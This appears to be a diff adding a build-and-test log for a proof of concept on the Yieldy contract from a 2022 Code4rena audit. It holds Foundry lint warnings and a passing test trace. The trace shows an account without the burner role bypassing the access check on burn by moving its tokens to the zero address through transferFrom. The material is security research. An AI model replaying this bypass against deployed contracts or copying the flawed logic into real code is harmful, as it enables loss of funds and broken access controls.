@@ -1,0 +1,133 @@
+### ac_code4rena__2022-06-yieldy__M11 start 2026-12-03T14:20:36+00:00
+    ╰ help: https://getfoundry.sh/forge/linting/uninitialized-state
+
+warning[uninitialized-state]: state variable is read but never written
+    ╭▸ contracts/code4rena/2022-06-yieldy/M11_Yieldy.sol:909:5
+    │
+909 │     uint256 public rebasingCredits; // total credits in system
+    │     ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+    │
+    ╰ help: https://getfoundry.sh/forge/linting/uninitialized-state
+
+warning[unsafe-typecast]: typecast can truncate values
+     ╭▸ contracts/code4rena/2022-06-yieldy/M11_Yieldy.sol:1626:19
+     │
+1626 │         uint8 v = uint8((uint256(vs) >> 255) + 27);
+     │                   ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ├ note: consider disabling this lint if you're certain the cast is safe
+     │       
+     │       // casting to 'uint8' is safe because [explain why]
+     │       // forge-lint: disable-next-line(unsafe-typecast)
+     │       
+     │       
+     ╰ help: https://getfoundry.sh/forge/linting/unsafe-typecast
+
+warning[encode-packed-collision]: `abi.encodePacked()` called with multiple dynamic type arguments; hash collisions possible
+     ╭▸ contracts/code4rena/2022-06-yieldy/M11_Yieldy.sol:1720:26
+     │
+1720 │         return keccak256(abi.encodePacked("\x19Ethereum Signed Message:\n", StringsUpgradeable.toString(s.length), s));
+     │                          ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/encode-packed-collision
+
+warning[block-timestamp]: usage of `block.timestamp` in a comparison may be manipulated by validators
+     ╭▸ contracts/code4rena/2022-06-yieldy/M11_Yieldy.sol:1979:17
+     │
+1979 │         require(block.timestamp <= deadline, "ERC20Permit: expired deadline");
+     │                 ━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/block-timestamp
+
+warning[missing-events-access-control]: `creditBalances` is changed without an event but is used for access control
+     ╭▸ contracts/code4rena/2022-06-yieldy/M11_Yieldy.sol:2232:9
+     │
+2232 │         creditBalances[msg.sender] = creditBalances[msg.sender] - creditAmount;
+     │         ━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/missing-events-access-control
+
+warning[missing-events-access-control]: `_allowances` is changed without an event but is used for access control
+     ╭▸ contracts/code4rena/2022-06-yieldy/M11_Yieldy.sol:2253:9
+     │
+2253 │         _allowances[_from][msg.sender] = newValue;
+     │         ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/missing-events-access-control
+
+warning[missing-events-access-control]: `creditBalances` is changed without an event but is used for access control
+     ╭▸ contracts/code4rena/2022-06-yieldy/M11_Yieldy.sol:2257:9
+     │
+2257 │         creditBalances[_from] = creditBalances[_from] - creditAmount;
+     │         ━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/missing-events-access-control
+
+warning[missing-events-access-control]: `creditBalances` is changed without an event but is used for access control
+     ╭▸ contracts/code4rena/2022-06-yieldy/M11_Yieldy.sol:2292:9
+     │
+2292 │         creditBalances[_address] = creditBalances[_address] + creditAmount;
+     │         ━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/missing-events-access-control
+
+warning[missing-events-access-control]: `creditBalances` is changed without an event but is used for access control
+     ╭▸ contracts/code4rena/2022-06-yieldy/M11_Yieldy.sol:2328:9
+     │
+2328 │         creditBalances[_address] = creditBalances[_address] - creditAmount;
+     │         ━━━━━━━━━━━━━━━━━━━━━━━━
+     │
+     ╰ help: https://getfoundry.sh/forge/linting/missing-events-access-control
+
+### build_exit=0
+No files changed, compilation skipped
+
+Ran 1 test for poc/ac_code4rena__2022-06-yieldy__M11/Yieldy_poc.t.sol:Yieldy_poc
+[PASS] test_transferFrom_burn_bypass() (gas: 224841)
+Traces:
+  [234441] Yieldy_poc::test_transferFrom_burn_bypass()
+    ├─ [291] Yieldy::MINTER_BURNER_ROLE() [staticcall]
+    │   └─ ← [Return] 0xcfd53186d792f1ec9d0679afc2dc3ffc86fc31fe1e0f342b838eb6c3eade62b3
+    ├─ [2739] Yieldy::hasRole(0xcfd53186d792f1ec9d0679afc2dc3ffc86fc31fe1e0f342b838eb6c3eade62b3, 0x000000000000000000000000000000000000bEEF) [staticcall]
+    │   └─ ← [Return] false
+    ├─ [0] VM::assertFalse(false) [staticcall]
+    │   └─ ← [Return]
+    ├─ [4767] Yieldy::balanceOf(0x000000000000000000000000000000000000bEEF) [staticcall]
+    │   └─ ← [Return] 100000000000000000000 [1e20]
+    ├─ [0] VM::assertEq(100000000000000000000 [1e20], 100000000000000000000 [1e20]) [staticcall]
+    │   └─ ← [Return]
+    ├─ [4767] Yieldy::balanceOf(0x0000000000000000000000000000000000000000) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::assertEq(0, 0) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::startPrank(0x000000000000000000000000000000000000bEEF)
+    │   └─ ← [Return]
+    ├─ [0] VM::expectRevert(custom error 0xf4844814)
+    │   └─ ← [Return]
+    ├─ [52615] Yieldy::burn(0x000000000000000000000000000000000000bEEF, 100000000000000000000 [1e20])
+    │   └─ ← [Revert] AccessControl: account 0x000000000000000000000000000000000000beef is missing role 0xcfd53186d792f1ec9d0679afc2dc3ffc86fc31fe1e0f342b838eb6c3eade62b3
+    ├─ [46055] Yieldy::approve(0x000000000000000000000000000000000000bEEF, 100000000000000000000 [1e20])
+    │   ├─ emit Approval(owner: 0x000000000000000000000000000000000000bEEF, spender: 0x000000000000000000000000000000000000bEEF, amount: 100000000000000000000 [1e20])
+    │   └─ ← [Return] true
+    ├─ [61411] Yieldy::transferFrom(0x000000000000000000000000000000000000bEEF, 0x0000000000000000000000000000000000000000, 100000000000000000000 [1e20])
+    │   ├─ emit Approval(owner: 0x000000000000000000000000000000000000bEEF, spender: 0x000000000000000000000000000000000000bEEF, amount: 0)
+    │   ├─ emit Transfer(from: 0x000000000000000000000000000000000000bEEF, to: 0x0000000000000000000000000000000000000000, amount: 100000000000000000000 [1e20])
+    │   └─ ← [Return] true
+    ├─ [0] VM::assertTrue(true) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::stopPrank()
+    │   └─ ← [Return]
+    ├─ [4767] Yieldy::balanceOf(0x000000000000000000000000000000000000bEEF) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::assertEq(0, 0) [staticcall]
+    │   └─ ← [Return]
+    ├─ [4767] Yieldy::balanceOf(0x0000000000000000000000000000000000000000) [staticcall]
+    │   └─ ← [Return] 100000000000000000000 [1e20]
+    ├─ [0] VM::assertEq(100000000000000000000 [1e20], 100000000000000000000 [1e20]) [staticcall]
+    │   └─ ← [Return]
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 939.57µs (280.36µs CPU time)
+
+Ran 1 test suite in 9.68ms (939.57µs CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
+### test_exit=0
